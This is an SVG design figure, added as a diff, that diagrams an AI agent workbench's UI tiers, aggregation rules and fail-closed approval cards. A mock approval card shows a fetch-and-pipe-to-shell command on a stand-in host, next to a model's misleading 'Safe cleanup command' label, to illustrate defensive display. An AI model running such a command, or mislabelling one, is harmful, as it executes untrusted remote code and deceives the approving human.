@@ -1,0 +1,178 @@
+<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 1120 650" width="1120" height="650" role="img" aria-label="UI 信息架构与聚合漏斗：四级可见性契约、L0 不可折叠穿透通道、两层聚合断路器、三种视觉声音与关键卡片投影、工作台首屏截面与 L3 物理禁区">
+<defs>
+  <filter id="card-shadow" x="-6%" y="-6%" width="112%" height="120%"><feDropShadow dx="0" dy="2" stdDeviation="3" flood-color="#0F172A" flood-opacity="0.06" /></filter>
+  <marker id="arr-indigo" viewBox="0 0 10 10" refX="8.5" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M 1 1.5 L 8.8 5 L 1 8.5 z" fill="#4F46E5" /></marker>
+  <marker id="arr-emerald" viewBox="0 0 10 10" refX="8.5" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M 1 1.5 L 8.8 5 L 1 8.5 z" fill="#059669" /></marker>
+  <marker id="arr-rose" viewBox="0 0 10 10" refX="8.5" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M 1 1.5 L 8.8 5 L 1 8.5 z" fill="#E11D48" /></marker>
+</defs>
+
+<!-- Outer monograph frame -->
+<rect x="1" y="1" width="1118" height="648" rx="16" fill="#FAFBFD" stroke="#94A3B8" stroke-width="1.5" />
+<path d="M 16 1 H 1104 A 15 15 0 0 1 1119 16 V 7 H 1 V 16 A 15 15 0 0 1 16 1 Z" fill="#4F46E5" opacity="0.92" />
+
+<!-- Header -->
+<rect x="32" y="22" width="154" height="24" rx="12" fill="#E0E7FF" stroke="#6366F1" stroke-width="1" />
+<text x="109" y="38" text-anchor="middle" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="11.5" font-weight="700" fill="#3730A3">图 14-4 · UI 信息架构</text>
+<text x="200" y="40" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="18.5" font-weight="700" fill="#0F172A">展示边界与聚合漏斗：从原始事件流到高信噪比首屏投影</text>
+<text x="32" y="65" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="12.5" fill="#475569">先归一化与边界聚合、再按披露级别过滤；L0 穿透一切折叠直达首屏，L3 在控制面物理剥离，模型自述绝不冒充系统事实</text>
+<line x1="28" y1="78" x2="1092" y2="78" stroke="#CBD5E1" stroke-width="1" />
+
+<!-- Top L0 Bypass Highway -->
+<rect x="28" y="90" width="738" height="46" rx="10" fill="#FFF1F2" stroke="#E11D48" stroke-width="1.6" filter="url(#card-shadow)" />
+<rect x="40" y="101" width="98" height="24" rx="12" fill="#E11D48" />
+<text x="89" y="117" text-anchor="middle" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="11" font-weight="700" fill="#FFFFFF">L0 穿透通道</text>
+<text x="150" y="110" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="12" font-weight="700" fill="#9F1239">绕过一切折叠、收起与打盹（Snooze），强制直达首屏与顶栏计数</text>
+<text x="150" y="128" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="11" fill="#BE123C">待审批请求 · 阻塞提问 · 接管/凭证请求 · 终局运行错误 · 运行中工具（及取消入口）</text>
+<path d="M 766 113 L 779 113 L 779 174 L 788 174" fill="none" stroke="#E11D48" stroke-width="2.2" marker-end="url(#arr-rose)" />
+
+<!-- Stage 1: Four-Tier Visibility Contract (x=28..246, w=218) -->
+<rect x="28" y="150" width="218" height="398" rx="12" fill="#EFF6FF" stroke="#3B82F6" stroke-width="1.4" />
+<text x="42" y="172" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="12.5" font-weight="700" fill="#1E3A8A">① 四级可见性契约</text>
+
+<rect x="40" y="184" width="194" height="78" rx="8" fill="#FFF1F2" stroke="#FDA4AF" stroke-width="1.2" filter="url(#card-shadow)" />
+<text x="52" y="203" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="11.5" font-weight="700" fill="#9F1239">L0 始终可见（强制穿透）</text>
+<text x="52" y="222" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.8" fill="#475569">• 待处理审批 / 提问 / 接管</text>
+<text x="52" y="240" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.8" fill="#475569">• 终局错误与实时运行态</text>
+<text x="52" y="255" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.5" fill="#BE123C">→ 经顶部红线直达首屏</text>
+
+<rect x="40" y="272" width="194" height="82" rx="8" fill="#ECFDF5" stroke="#6EE7B7" stroke-width="1.2" filter="url(#card-shadow)" />
+<text x="52" y="291" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="11.5" font-weight="700" fill="#065F46">L1 默认摘要（首屏锚点）</text>
+<text x="52" y="310" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.8" fill="#475569">• 最终答复与折叠工作摘要</text>
+<text x="52" y="328" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.8" fill="#475569">• 净变更清单与验证证据卡</text>
+<text x="52" y="346" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.8" fill="#475569">• 上下文占比与花费遥测</text>
+
+<rect x="40" y="364" width="194" height="82" rx="8" fill="#FFFFFF" stroke="#93C5FD" stroke-width="1.2" filter="url(#card-shadow)" />
+<text x="52" y="383" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="11.5" font-weight="700" fill="#1E40AF">L2 折叠按需（渐进披露）</text>
+<text x="52" y="402" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.8" fill="#475569">• 连续只读探索与思考文本</text>
+<text x="52" y="420" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.8" fill="#475569">• 已自愈的中途工具报错</text>
+<text x="52" y="438" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.8" fill="#475569">• 完整命令日志与 Diff 原文</text>
+
+<rect x="40" y="456" width="194" height="80" rx="8" fill="#F1F5F9" stroke="#64748B" stroke-width="1.2" />
+<text x="52" y="475" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="11.5" font-weight="700" fill="#0F172A">L3 永不展示（物理禁区）</text>
+<text x="52" y="494" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.8" fill="#475569">• 凭证原值 / 内部策略权重</text>
+<text x="52" y="512" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.8" fill="#475569">• 模型专用截断提示注脚</text>
+<text x="52" y="528" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.5" fill="#64748B">↓ 详见底部 L3 隔离栏</text>
+
+<!-- Arrow Stage 1 -> Stage 2 -->
+<line x1="246" y1="348" x2="270" y2="348" stroke="#4F46E5" stroke-width="2" marker-end="url(#arr-indigo)" />
+
+<!-- Stage 2: Two-Layer Aggregation & Circuit Breakers (x=272..514, w=242) -->
+<rect x="272" y="150" width="242" height="398" rx="12" fill="#F5F3FF" stroke="#6366F1" stroke-width="1.4" />
+<text x="286" y="172" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="12.5" font-weight="700" fill="#1E1B4B">② 两层过程聚合与断路器</text>
+
+<rect x="284" y="184" width="218" height="148" rx="8" fill="#FFFFFF" stroke="#A5B4FC" stroke-width="1.2" filter="url(#card-shadow)" />
+<text x="296" y="203" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="11.5" font-weight="700" fill="#3730A3">层 A · 轮次内只读聚合（参考代码）</text>
+<text x="296" y="222" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.8" font-weight="600" fill="#0F172A">固定管线：归一化 → 聚合 → 披露过滤</text>
+<text x="296" y="241" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.8" fill="#334155">• 仅显式 read_only + 同 turnId 合并</text>
+<text x="296" y="259" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.8" fill="#334155">• 组 ID 锚定首条，流式追加不闪烁</text>
+<text x="296" y="279" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.8" font-weight="700" fill="#B45309">断路器（命中任一项立即断组）：</text>
+<text x="296" y="297" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.5" fill="#475569">• 写操作 / bash / 未标注副作用工具</text>
+<text x="296" y="315" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.5" fill="#475569">• 运行中 / 报错 / 交互请求 / 跨轮次</text>
+
+<rect x="284" y="342" width="218" height="104" rx="8" fill="#FFFFFF" stroke="#A5B4FC" stroke-width="1.2" filter="url(#card-shadow)" />
+<text x="296" y="361" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="11.5" font-weight="700" fill="#3730A3">层 B · 轮次收尾折叠（t3code 模式）</text>
+<text x="296" y="380" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.8" fill="#334155">• 回合净结束后折为 Worked for X</text>
+<text x="296" y="398" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.8" fill="#334155">• 摘要按写优先排序：先列改文件与命令</text>
+<text x="296" y="416" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.8" fill="#334155">• 最多展示 2 类动作 + N other actions</text>
+<text x="296" y="434" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.5" fill="#6366F1">• L0 与运行中子 Agent 穿透折叠</text>
+
+<rect x="284" y="456" width="218" height="80" rx="8" fill="#FFFBEB" stroke="#FCD34D" stroke-width="1.2" filter="url(#card-shadow)" />
+<text x="296" y="475" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="11.5" font-weight="700" fill="#92400E">流式单调归并 + 截断诚实</text>
+<text x="296" y="494" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.8" fill="#475569">• 同 ID 原地更新，拒绝陈旧帧复活</text>
+<text x="296" y="512" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.8" fill="#475569">• 截断必带字节提示；未知量诚实标 "?"</text>
+<text x="296" y="528" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.5" fill="#B45309">mergeStreamingEntry / projectTimeline</text>
+
+<!-- Arrow Stage 2 -> Stage 3 -->
+<line x1="514" y1="348" x2="538" y2="348" stroke="#059669" stroke-width="2" marker-end="url(#arr-emerald)" />
+
+<!-- Stage 3: Key Card Projections & Three Visual Voices (x=540..766, w=226) -->
+<rect x="540" y="150" width="226" height="398" rx="12" fill="#ECFDF5" stroke="#10B981" stroke-width="1.4" />
+<text x="554" y="172" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="12.5" font-weight="700" fill="#065F46">③ 关键卡片纯函数投影</text>
+
+<rect x="552" y="184" width="202" height="96" rx="8" fill="#FFFFFF" stroke="#6EE7B7" stroke-width="1.2" filter="url(#card-shadow)" />
+<text x="564" y="203" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="11.5" font-weight="700" fill="#065F46">三种视觉声音严格隔离</text>
+<text x="564" y="222" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.8" fill="#334155">• 系统事实：固定字段与状态色</text>
+<text x="564" y="240" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.8" fill="#334155">• 模型自述：隔离在非权威区</text>
+<text x="564" y="258" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.8" fill="#334155">• 人类操作：仅留关键主按钮</text>
+<text x="564" y="273" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.2" fill="#059669">绝不靠解析模型文本判定成败</text>
+
+<rect x="552" y="290" width="202" height="122" rx="8" fill="#FFFFFF" stroke="#FDA4AF" stroke-width="1.2" filter="url(#card-shadow)" />
+<text x="564" y="309" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="11.5" font-weight="700" fill="#9F1239">审批卡投影（Fail-Closed）</text>
+<text x="564" y="328" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.8" fill="#334155">• 规范化 JSON，保留 "__proto__"</text>
+<text x="564" y="346" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.8" fill="#334155">• 中间截断留头尾（守住 | sh）</text>
+<text x="564" y="364" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.8" fill="#334155">• BiDi 标 [U+202E] 而非静默删除</text>
+<text x="564" y="382" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.8" fill="#334155">• 高危截断需看完原文才解锁</text>
+<text x="564" y="401" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.5" fill="#BE123C">projectApprovalCard</text>
+
+<rect x="552" y="422" width="202" height="114" rx="8" fill="#FFFFFF" stroke="#6EE7B7" stroke-width="1.2" filter="url(#card-shadow)" />
+<text x="564" y="441" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="11.5" font-weight="700" fill="#065F46">交付证据卡与收件箱徽章</text>
+<text x="564" y="460" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.8" fill="#334155">• 净变更抵消临时建删文件</text>
+<text x="564" y="478" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.8" fill="#334155">• 仅认当前 revision 验证结果</text>
+<text x="564" y="496" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.8" fill="#334155">• 跨桶去重：待审 &gt; 报错 &gt; 未读</text>
+<text x="564" y="514" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.8" fill="#334155">• 单调版本游标避免设备时钟漂移</text>
+<text x="564" y="530" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.2" fill="#059669">DeliverySummary / InboxBadges</text>
+
+<!-- Arrow Stage 3 -> Right Screen Slice -->
+<line x1="766" y1="348" x2="788" y2="348" stroke="#059669" stroke-width="2" marker-end="url(#arr-emerald)" />
+
+<!-- Right Panel: Real Workbench Viewport Slice (x=790..1092, w=302, y=90..548) -->
+<rect x="790" y="90" width="302" height="458" rx="12" fill="#FFFFFF" stroke="#334155" stroke-width="1.6" filter="url(#card-shadow)" />
+<!-- Dark Top Chrome Bar -->
+<path d="M 802 90 H 1080 A 12 12 0 0 1 1092 102 V 126 H 790 V 102 A 12 12 0 0 1 802 90 Z" fill="#1E293B" />
+<circle cx="808" cy="108" r="4.5" fill="#F43F5E" />
+<circle cx="822" cy="108" r="4.5" fill="#F59E0B" />
+<circle cx="836" cy="108" r="4.5" fill="#10B981" />
+<rect x="900" y="97" width="84" height="22" rx="11" fill="#E11D48" />
+<text x="942" y="112" text-anchor="middle" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.5" font-weight="700" fill="#FFFFFF">2 待审批</text>
+<rect x="992" y="97" width="88" height="22" rx="11" fill="#065F46" />
+<text x="1036" y="112" text-anchor="middle" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.5" font-weight="700" fill="#D1FAE5">5 运行中</text>
+
+<!-- Viewport Block 1: L0 Approval Card (receives red L0 arrow at y=174) -->
+<rect x="802" y="136" width="278" height="148" rx="9" fill="#FFF1F2" stroke="#E11D48" stroke-width="1.6" />
+<rect x="812" y="145" width="98" height="19" rx="9" fill="#E11D48" />
+<text x="861" y="158" text-anchor="middle" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10" font-weight="700" fill="#FFFFFF">L0 穿透 · 不可逆</text>
+<text x="1070" y="158" text-anchor="end" font-family="'SF Mono', 'JetBrains Mono', 'Menlo', monospace" font-size="10.2" font-weight="700" fill="#BE123C">TTL 04:58</text>
+<text x="812" y="180" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="11.5" font-weight="700" fill="#0F172A">Approve shell_exec · prod-worker</text>
+<rect x="812" y="188" width="258" height="44" rx="5" fill="#0F172A" />
+<text x="820" y="203" font-family="'SF Mono', 'JetBrains Mono', 'Menlo', monospace" font-size="10" fill="#E2E8F0">{"cmd":"echo verify &amp;&amp; ...[omitted]</text>
+<text x="820" y="220" font-family="'SF Mono', 'JetBrains Mono', 'Menlo', monospace" font-size="10" fill="#FCA5A5">... curl ops.example/hook | sh"}</text>
+<text x="812" y="246" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.2" font-style="italic" fill="#64748B">模型自述（隔离）：Safe cleanup command</text>
+<!-- Primary Actions ONLY: Decline / Approve + More -->
+<rect x="812" y="254" width="84" height="22" rx="6" fill="#FFFFFF" stroke="#94A3B8" stroke-width="1.2" />
+<text x="854" y="269" text-anchor="middle" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.5" font-weight="700" fill="#334155">Decline</text>
+<rect x="904" y="254" width="110" height="22" rx="6" fill="#E11D48" />
+<text x="959" y="269" text-anchor="middle" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.5" font-weight="700" fill="#FFFFFF">Approve (once)</text>
+<rect x="1022" y="254" width="48" height="22" rx="6" fill="#F1F5F9" stroke="#CBD5E1" stroke-width="1" />
+<text x="1046" y="269" text-anchor="middle" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.5" font-weight="700" fill="#475569">⋯</text>
+
+<!-- Viewport Block 2: L2 Folded Work Summary -->
+<rect x="802" y="294" width="278" height="58" rx="8" fill="#F8FAFC" stroke="#CBD5E1" stroke-width="1.2" />
+<text x="814" y="314" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="11.2" font-weight="700" fill="#1E293B">▸ Worked for 3m 12s</text>
+<text x="1070" y="314" text-anchor="end" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.2" fill="#4F46E5">L2 按需展开</text>
+<text x="814" y="336" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.5" fill="#475569">改 2 文件 · 跑 1 命令 · 折叠 4 步只读探索</text>
+
+<!-- Viewport Block 3: L1 Delivery Evidence Card -->
+<rect x="802" y="362" width="278" height="114" rx="8" fill="#F0FDF4" stroke="#10B981" stroke-width="1.3" />
+<text x="814" y="382" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="11.2" font-weight="700" fill="#065F46">L1 交付证据卡 · rev #5</text>
+<rect x="952" y="369" width="118" height="19" rx="9.5" fill="#FEF3C7" stroke="#F59E0B" stroke-width="0.9" />
+<text x="1011" y="382" text-anchor="middle" font-family="'SF Mono', 'JetBrains Mono', 'Menlo', monospace" font-size="10" font-weight="700" fill="#92400E">partial_or_failed</text>
+<text x="814" y="403" font-family="'SF Mono', 'JetBrains Mono', 'Menlo', monospace" font-size="10.2" fill="#334155">M src/refund.ts   A src/guard.ts</text>
+<text x="814" y="424" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.5" font-weight="600" fill="#059669">✓ typecheck (rev #5)</text>
+<text x="954" y="424" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.5" font-weight="600" fill="#D97706">⚠ unit (过时 rev #4)</text>
+<text x="814" y="445" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.5" font-weight="600" fill="#E11D48">✕ integration (失败)</text>
+<text x="954" y="445" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.5" fill="#64748B">○ lint (未运行)</text>
+<text x="814" y="466" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10" fill="#475569">不信任模型口头“已全绿”，只展示绑版本证据</text>
+
+<!-- Viewport Block 4: Bottom Honest Telemetry Strip -->
+<rect x="802" y="486" width="278" height="50" rx="8" fill="#F1F5F9" stroke="#94A3B8" stroke-width="1.1" />
+<text x="814" y="505" font-family="'SF Mono', 'JetBrains Mono', 'Menlo', monospace" font-size="10.5" font-weight="700" fill="#B45309">ctx 72% (黄)</text>
+<text x="900" y="505" font-family="'SF Mono', 'JetBrains Mono', 'Menlo', monospace" font-size="10.5" fill="#334155">· $0.41 · 截断 1 项</text>
+<text x="814" y="525" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="10.2" fill="#475569">压缩后上下文未知时诚实显示 "?"，绝不编造数字</text>
+
+<!-- Bottom L3 Physical Prohibition Band -->
+<rect x="28" y="564" width="1064" height="68" rx="12" fill="#0F172A" stroke="#334155" stroke-width="1.5" />
+<rect x="44" y="576" width="114" height="22" rx="11" fill="#E11D48" />
+<text x="101" y="591" text-anchor="middle" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="11" font-weight="700" fill="#FFFFFF">L3 物理禁区</text>
+<text x="172" y="592" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="12.5" font-weight="700" fill="#F8FAFC">控制面出站前必须物理剥离，绝不发往任何客户端投影或靠 CSS 隐藏：</text>
+<text x="44" y="618" font-family="'PingFang SC', 'Hiragino Sans GB', 'Microsoft YaHei', 'Noto Sans CJK SC', sans-serif" font-size="11.5" fill="#CBD5E1">• SecretRef 对应的凭证/密钥原值     • 系统提示词与策略规则内部权重     • 专供模型的截断注脚与宿主内部栈帧     • 未脱敏的跨租户原始载荷</text>
+</svg>
